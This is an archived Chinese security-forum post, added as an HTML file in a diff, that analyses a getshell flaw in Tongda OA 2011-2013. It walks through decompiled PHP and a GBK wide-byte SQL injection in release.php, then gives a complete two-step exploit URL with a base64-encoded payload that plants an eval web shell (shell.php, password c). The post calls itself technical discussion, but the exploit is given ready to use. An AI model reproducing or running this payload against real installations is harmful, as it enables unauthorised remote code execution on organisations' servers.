@@ -1,0 +1,285 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>通达OA 2011-2013 通杀GETSHELL</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>通达OA 2011-2013 通杀GETSHELL</h1>
+
+<div class="meta">
+
+作者：Rices
+
+<br>
+
+发布时间：2013-01-30 00:23:21
+
+<br>
+
+浏览：11763
+
+&nbsp;&nbsp;
+
+评论：95
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">通达OA 2011-2013 通杀GETSHELL</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-01-30 00:23:21</span>
+<span class="meta_comments"><a href="articles-21859.html#comments">95</a></span>
+                        <span class="meta_author"><a href="members-profile-5336.html" title="Rices" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Rices</a></span>
+                        <span class="meta_eyes">11763</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+<font size="4"><font color="#ff0000"><strong>声明:</strong></font></font><font color="#0000ff"><br>
+</font><br>
+<br>
+<font size="4"><font color="#ff0000"></font></font><font color="#0000ff">此程序应用于非常多的政府机构, 教育机构, 以及各大一流公司(中国电信等)!<br>
+请各位看完本文后不要试图对任何使用本程序的网站进行破坏攻击入侵等...<br>
+本人发此贴纯属技术交流探讨, 并无怂恿别人去尝试攻击的意思!<br>
+若不接受以上条件的请自觉关闭, 由此产生的后果与作者(本人)无关!</font><br>
+<br>
+<font color="#0000ff">听说土司要送书了, 还是凑凑分子吧, 当然书我是不会要的, 留给需要的人吧~</font><br>
+<font color="#0000ff">因为要帮某同学找回面子, 所以读了下此程序, 因为这个程序是一个安装包, 安装后集成了mysql和apache, 并且代码是zend加密的, 所以要先解密才能读, 废话不多说, 进入正题吧~</font><br>
+<br>
+<br>
+<font size="4"><font color="#ff0000"><strong>正文:</strong></font></font><br>
+<font color="#0000ff"><br>
+</font><br>
+<font color="#0000ff">此程序通篇的gbk编码是他的硬伤, 基本上80%的SQL语句都能控制, 但是由于在进入数据库的时候检测了select和union, 而且此程序加密方式也很蛋疼, 所以注入方面就不考虑了.</font><br>
+<font color="#0000ff"><div id="code0"><pre><code class="php"> // inc/conn.php[/color]<br>
+function exequery( $C, $Q, $LOG = FALSE ){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if ( !$LOG ){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $POS = stripos( $Q, "union" ); //检测union<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if ( $POS !== FALSE &amp;&amp; stripos( $Q, "select", $POS ) !== FALSE ){ //union存在再检测select<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;exit( );<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $POS = stripos( $Q, "into" ); //检测into outfile<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if ( $POS !== FALSE &amp;&amp; ( stripos( $Q, "outfile", $POS ) !== FALSE || stripos( $Q, "dumpfile", $POS ) !== FALSE ) ){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;exit( );<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if ( gettype( $C ) != "resource" ){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; printerror( _( "无效的数据库连接" )."&lt;br&gt;&lt;b&gt;"._( "SQL语句:" )."&lt;/b&gt; ".$Q, $LOG );<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; return FALSE;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$cursor = @mysql_query( $Q, $C );<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if ( !$cursor ){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; printerror( "&lt;b&gt;"._( "SQL语句:" )."&lt;/b&gt; ".$Q, $LOG );<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return $cursor;<br>
+}</code></pre></div></font><font color="#0000ff"><br>
+注入放弃的话那就必须得找点杀伤力大的东西了, 首先想到的就是getshell, 经过一翻观察, 此程序的getshell还是非常多的, 并且此程序基本上没用到类, 简而言之就是一个功能一个文件 = =</font><br>
+<font color="#0000ff">够蛋疼了吧, 怪不得文件多的一逼... </font><br>
+<font color="#0000ff">继续观察, 就发现了这么一个函数 笑嘻嘻..</font><br>
+<font color="#0000ff"><div id="code1"><pre><code class="php"> //&nbsp;&nbsp;general\crm\studio\modules\EntityRelease\CreateIndexFile.php[/color]<br>
+function createIndex( $ENTITY_NAME, $APP_PATH ){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;global $ROOT_PATH;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$filePath = $ROOT_PATH."general/".$APP_PATH;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if ( !file_exists( $filePath ) ){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; mkdir( $filePath, 448 );<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$fileName = $filePath."/index.php";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$file = fopen( $fileName, "w" );<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$fileContent = createindexcontent( $ENTITY_NAME );&nbsp;&nbsp;//关键<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;fwrite( $file, $fileContent );<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;fclose( $file );<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;createopjs( $filePath );<br>
+}</code></pre></div></font><br>
+<font color="#0000ff">并且general\crm\studio\modules\EntityRelease\目录下还有以下文件全都有这种类似的函数:</font><br>
+<font color="#0000ff">CreateDeleteFile.php, CreateDetailFile.php, CreateEditFile.php, CreateFastUpdateFile.php, CreateUpdateFile.php</font><br>
+<font color="#0000ff">这些其实都是可以getshell的, 这里就主要讲</font><font color="#ff0000">CreateIndexFile.php</font><font color="#0000ff">文件的getshell</font><br>
+<br>
+<font color="#0000ff">我们继续看createindexcontent函数, 因为文件的内容是由这个函数返回的:</font><font color="#0000ff"><div id="code2"><pre><code class="php">&nbsp;&nbsp;// general\crm\studio\modules\EntityRelease\CreateIndexFile.php[/color]<br>
+function createIndexContent( $ENTITY_NAME ){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$fileStr .= createindexphpheader( $ENTITY_NAME );<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$fileStr .= createindexhtml( );<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return $fileStr;<br>
+}</code></pre></div></font><br>
+<font color="#0000ff"><br>
+继续看createindexphpheader函数, 看到到底是怎么处理值的:</font><br>
+<font color="#0000ff"><div id="code3"><pre><code class="php">&nbsp;&nbsp;// general\crm\studio\modules\EntityRelease\CreateIndexFile.php<br>
+function createIndexPHPHeader( $ENTITY_NAME ){[/color]<br>
+$fileStr .= "&lt;?php\r\n\tinclude_once(\"general/crm/apps/crm/header.php\");\r\n\tinclude_once(\$g_CRM_PATH.\"/include/interface/list.interface.php\");\r\n\tinclude_once(\$g_STUDIO_PATH.\"/include/utility.ui.php\");\r\n\tinclude_once(\$g_PLATFORM_PATH.\"/base/auth.func.php\");\r\n\tinclude_once(\$g_STUDIO_PATH.\"/include/entity.class.php\");\r\n\tinclude_once(\$g_STUDIO_PATH.\"/include/entityAction.php\");\r\n\tinclude_once(\$g_STUDIO_PATH.\"/include/conditional.php\");\r\n\tinclude_once(\"inc/utility_org.php\");\r\n\tinclude_once(\"inc/utility_file.php\");\r\n\tinclude_once(\$g_CRM_PATH.\"/include/general.func.php\");\r\n\t[/color][color=#ff0000][b]\$ENTITY = \"".$ENTITY_NAME."\";[/b][/color][color=#0000ff]\r\n\tif(\$USER_VIEW == \"\"){\r\n\t\t\$USER_VIEW = getDefaultUView(\$ENTITY, \$LOGIN_USER_ID); //创建默认视图未处理\r\n\t}\r\n\t\$ModuleInfoArr = getModuleInfo(\$ENTITY);\r\n\t\$FieldDetialInfoARR = FieldDetialInfo(\$USER_VIEW);\r\n\t\$WHERE_CLAUSE = getWhereSQL(\$_SERVER['QUERY_STRING']);\r\n\t\$MODULE_ACTION = getModuleActionStr(\$ENTITY, \$USER_VIEW);\r\n\t\$MODULE_NORMAL_STR = getModuleNormalSearchStr(\$ENTITY);\r\n\t\$views = getUserViewList(\$ENTITY, \$LOGIN_USER_ID, \$LOGIN_DEPT_ID, \$LOGIN_USER_PRIV);\r\n\t\$VIEW_OPTION_TMPL = getViewSelOptionTmpl(\$views, \$USER_VIEW);\r\n\t\$PAGE_SIZE = \$_GET[\"PAGE_SIZE\"] == \"\" ? 10 : \$_GET[\"PAGE_SIZE\"];\r\n\t\$query = getViewQueryCountSQL(\$USER_VIEW, \$ENTITY, \$WHERE_CLAUSE, \$EXTENSION_AUTHORITY_CLAUSE);\r\n\t\$cursor = exequery(\$connection, \$query);\r\n\tif(\$result = mysql_fetch_array(\$cursor)){\r\n\t\t\$TOTAL_SIZE = \$result[0];\r\n\t}\r\n\t\$TOTAL_PAGE = ceil(\$TOTAL_SIZE/\$PAGE_SIZE);\r\n\tif(\$CUR_PAGE &lt; 1){ \$CUR_PAGE = 1; }\r\n\tif(\$CUR_PAGE &gt; \$TOTAL_PAGE){ \$CUR_PAGE = \$TOTAL_PAGE; }\r\n\t\$query = getViewQuerySQL(\$USER_VIEW, \$ENTITY, \$PAGE_SIZE, \$CUR_PAGE, \$ORDERFIELD, \$ORDERTYPE, \r\n\t\$WHERE_CLAUSE, \$CONFIGARR, \$EXTENSION_AUTHORITY_CLAUSE);\r\n\t\$cursor = exequery(\$connection, \$query);\r\n\r\n\t\$LIST_VIEW_DATA_HEAD_TMPL = getListViewHeaderTmpl(\$FieldDetialInfoARR, \$ORDERFIELD, \$ORDERTYPE, \$CONFIGARR);\r\n\t\$colorSchema = getColorSchema(\$USER_VIEW);\r\n\t\$LIST_VIEW_DATA_BODY_TMPL = getListViewDataBodyTmpl(\$cursor, \$FieldDetialInfoARR, \$colorSchema, \$PAGE_SIZE);\r\n\t\$QuickLinkStr = getModuleQuickLinkStr();\r\n\t\$RevisionHistoryStr = getModuleRevisionHistoryStr(\$ENTITY, \$EXTENSION_AUTHORITY_CLAUSE);\r\n\t\$FastNewStr = getModuleFastNewStr(\$ENTITY);\r\n?&gt;\r\n";[/color]<br>
+return $fileStr;</code></pre></div><font color="#0000ff">忽略其他垃圾字符, 老夫的钛合金狗眼立马就看到了<font color="Red"><strong>\$ENTITY = \"".$ENTITY_NAME."\";</strong></font>, 好了, 既然文件里面有这一串赋值, 并且是在双引号里面, 那神马都好办了~~</font><br>
+<br>
+<font color="#0000ff">搜索发现同为general\crm\studio\modules\EntityRelease\目录的release.php文件调用了createIndex函数</font><br>
+<font color="#0000ff"><div id="code4"><pre><code class="php"> // general\crm\studio\modules\EntityRelease\release.php[/color]<br>
+include_once( "general/crm/studio/header.php" );<br>
+include_once( "file.func.php" );<br>
+include_once( $g_STUDIO_PATH."/include/entity.class.php" );<br>
+if ( $entity_name != "" ){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$APP_PATH = getapppath( $entity_name );&nbsp;&nbsp;//取得路径<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if ( $APP_PATH == "" ){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;message( "", _( "未找到发布路径！" ) );<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;echo "&lt;center&gt;&lt;input type=\"button\" class=\"BigButton\" value="._( "返回" )." onclick=\"window.location.href='./index.php'\"&gt;&lt;/center&gt;";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;exit( );<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;include_once( "CreateIndexFile.php" );<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;createindex( $entity_name, $APP_PATH ); // GETSHELL<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;include_once( "CreateEditFile.php" );<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;createeditfile( $entity_name, $APP_PATH );<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;include_once( "CreateUpdateFile.php" );<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;createupdatefile( $entity_name, $APP_PATH );<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;include_once( "CreateDetailFile.php" );<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;createdetailfile( $entity_name, $APP_PATH );<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;include_once( "CreateFastUpdateFile.php" );<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;createfastupdatefile( $entity_name, $APP_PATH );<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;include_once( "CreateDeleteFile.php" );<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;createdeletefile( $entity_name, $APP_PATH );<br>
+}</code></pre></div></font><font color="#0000ff"><br>
+可以看到这里要先用getapppath函数获取文件路径, 如果获取失败也就不能getshell了, 那就来看看getapppath函数长什么样子吧 -.-</font><br>
+<font color="#0000ff"><div id="code5"><pre><code class="php"> // general\crm\studio\modules\EntityRelease\file.func.php[/color]<br>
+function getAppPath( $entity_name ){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;global $connection;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$query = "select sys_function.FUNC_CODE as FUNC_CODE from sys_function,crm_sys_entity where sys_function.FUNC_ID = crm_sys_entity.menu_id and crm_sys_entity.entity_name = '".$entity_name."'";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$cursor = exequery( $connection, $query );<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if ( $row = mysql_fetch_array( $cursor ) ){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $APP_PATH = $row['FUNC_CODE'];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return $APP_PATH;<br>
+}</code></pre></div></font><br>
+<font color="#0000ff">看来这里的路径是通过sys_function表的FUNC_CODE字段获取, sys_function表是这样的</font><br>
+<br>
+<font color="#0000ff"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1301/1301292352be7fa70d9ef6ba85.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1301/1301292352be7fa70d9ef6ba85.jpg" class="size-full visible animated" width="480px"></a></div><br>
+</font><br>
+<font color="#0000ff">那么我们现在要把代码写进email目录, 那自然就要把sql语句构造成这样才醒 </font><br>
+<font color="#0000ff"><div class="quote"><blockquote>select sys_function.FUNC_CODE as FUNC_CODE from sys_function,crm_sys_entity where sys_function.FUNC_ID = crm_sys_entity.menu_id and crm_sys_entity.entity_name = '1' or sys_function.FUNC_ID=1</blockquote></div></font><br>
+<br>
+<font color="#0000ff">可能有童鞋会说你丫说个蛋吧, 有引号包围, 你还构造个JB -.-</font><br>
+<font color="#0000ff">亲们俺前面就说此程序通篇gbk, so... 相信大家都懂了~~~</font><br>
+<font color="#0000ff">但是这里问题来了$entity_name作为SQL语句里面的值, 同时也是写入文件的时候我们要写入的代码, 所以这里必须要同时满足SQL执行成功并且加入我们的php代码, 那么$entity_name我们就得这样来构造了~</font><br>
+<font color="#0000ff"><div class="quote"><blockquote>entity_name=1%d5' or sys_function.FUNC_ID=1# ${ fputs(fopen(base64_decode(c2hlbGwucGhw),w),base64_decode(PD9waHAgQGV2YWwoJF9QT1NUW2NdKTsgPz5vaw))}</blockquote></div></font><br>
+<font color="#0000ff">这样整个SQL语句实际上就变成了</font><br>
+<font color="#0000ff"><div class="quote"><blockquote>select sys_function.FUNC_CODE as FUNC_CODE from sys_function,crm_sys_entity where sys_function.FUNC_ID = crm_sys_entity.menu_id and crm_sys_entity.entity_name = '1誠' or sys_function.FUNC_ID=1# ${ fputs(fopen(base64_decode(c2hlbGwucGhw),w),base64_decode(PD9waHAgQGV2YWwoJF9QT1NUW2NdKTsgPz5vaw))}</blockquote></div></font><br>
+<font color="#0000ff">so...这样就同时满足了我们的两个需求了~ 执行下看看效果吧, </font><br>
+<br>
+<font color="#0000ff"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1301/13013000122d926e93cf3da7ec.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1301/13013000122d926e93cf3da7ec.jpg" class="size-full visible animated" width="480px"></a></div><br>
+</font><br>
+<font color="#0000ff">运行后email目录的index.php文件变成了这样了~</font><br>
+<br>
+<font color="#0000ff"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1301/130130001433a68de40d807eb2.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1301/130130001433a68de40d807eb2.jpg" class="size-full visible animated" width="480px"></a></div><br>
+</font><br>
+<font color="#0000ff">相信大家都懂了, 再访问下email\index.php文件, shell.php就在目录下生成了~~</font><br>
+<br>
+<font color="#0000ff"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1301/1301300016694fa69e6c630dec.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1301/1301300016694fa69e6c630dec.jpg" class="size-full visible animated" width="480px"></a></div><br>
+</font><br>
+<font color="#0000ff"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1301/1301300016179bec071ccbda4b.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1301/1301300016179bec071ccbda4b.jpg" class="size-full visible animated" width="480px"></a></div><br>
+</font><br>
+<font color="#0000ff">丢个EXP吧, 请本机测试, 不要攻击其他网站, 再次声明!</font><br>
+<font color="#0000ff"><div id="code6"><pre><code>第一步: [GET]http://site/general/crm/studio/modules/EntityRelease/release.php?entity_name=1%d5'%20or%20sys_function.FUNC_ID=1%23%20${%20fputs(fopen(base64_decode(c2hlbGwucGhw),w),base64_decode(PD9waHAgQGV2YWwoJF9QT1NUW2NdKTsgPz5vaw))}<br>
+<br>
+第二步: [GET]http://site/general/email/index.php<br>
+<br>
+SHELL: http://site/general/email/shell.php 密码C</code></pre></div></font><br>
+<br>
+<font color="#0000ff">此程序写的非常乱, 不知道是因为解密后的原因还是程序员本身就这样写的, 还有几处不需要登录的通杀getshell,&nbsp;&nbsp;这里就不发了, 危害大了不好</font><br>
+<font color="#0000ff">有心的同学可以自己读读, 很容易就发现的 o(∩_∩)o ~~</font><br>
+<font color="#0000ff"><br>
+</font><br>
+<strong><font color="#ff0000">免跨省声明: </font></strong><br>
+<strong><font color="#ff0000">1. 以上所有言语非本人所写 也非本人所想 如果用于非法更与本人无关!</font></strong><br>
+<strong><font color="#ff0000">2. 以上所有工具非本人所写 也非本人所想 如果用于非法更与本人无关!</font></strong><br>
+<strong><font color="#ff0000">3. 本人由于被不明外星物种控制所以被迫"发表以上内容"&nbsp;&nbsp;其内容并非本人本意!!</font></strong></font></div><font color="#0000ff">
+</font></div><font color="#0000ff">
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/53/36_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5336.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">Rices</span></a><span class="posts">154篇文章</span><span class="posts">2133篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+</font>
+
+</body>
+
+</html>
